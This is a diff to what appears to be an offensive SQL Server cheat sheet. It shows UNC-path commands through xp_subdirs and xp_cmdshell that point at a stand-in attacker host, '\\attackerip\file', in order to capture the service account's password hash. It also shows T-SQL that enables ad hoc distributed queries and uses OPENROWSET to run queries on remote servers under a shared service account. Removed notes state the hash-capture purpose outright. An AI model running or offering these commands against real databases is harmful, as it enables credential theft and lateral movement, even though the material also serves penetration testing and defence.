@@ -186,30 +186,33 @@ GO
 xp_subdirs '\\attackerip\file'
 </pre>
 
-**xp_cmdshell **
+**xp_cmdshell**
 <pre>
 -- xp_cmdshell 
 xp_cmdshell 'dir \\attackerip\file'
 </pre>
 
--- OpenRowSet 
-General Notes:
-- 2k5 and up
-- You must be a sysadmin. Running the TSQL below with can be used to capture the SQL Server service account password hash.
-- This can also be used to transparently execute commands on remote SQL Servers; IF the servers share a service account and you are running as a sysadmin. This is just exploiting shared service accounts in a new way.
+**OpenRowSet**
 
+This should work on SQL Server 2005 and later.  This technique can also be used to transparently execute commands on remote SQL Servers if the servers share a service account and you are running as a sysadmin. This is just exploiting shared service accounts in another way.
+
+<pre>
+-- Enable advanced options
 EXEC sp_configure 'show advanced options', 1
 RECONFIGURE
 GO
+
+-- Enabled ad hoc queries
 EXEC sp_configure 'ad hoc distributed queries', 1
 RECONFIGURE
 GO
 
--- passthrough sql service auth if your a sysadmin
+-- Execute SQL query on a remote SQL Server as a sysadmin.  This uses the SQL Server service account to authenticate to the remote SQL Server instance. 
 DECLARE @sql NVARCHAR(MAX)
-set @sql = 'select a.* from openrowset(''SQLNCLI'', ''Server=evilserver;Trusted_Connection=yes;'', ''select * from master.dbo.sysdatabases'') as a'
+set @sql = 'select a.* from openrowset(''SQLNCLI'', ''Server=SQLSERVER2;Trusted_Connection=yes;'', ''select * from master.dbo.sysdatabases'') as a'
 select @sql
 EXEC sp_executeSQL @sql
+</pre>
 
 --Excel 2007-2010 (unc injection)
 -- requires ad-hoc queries to be enabled, but then it can be run by any login
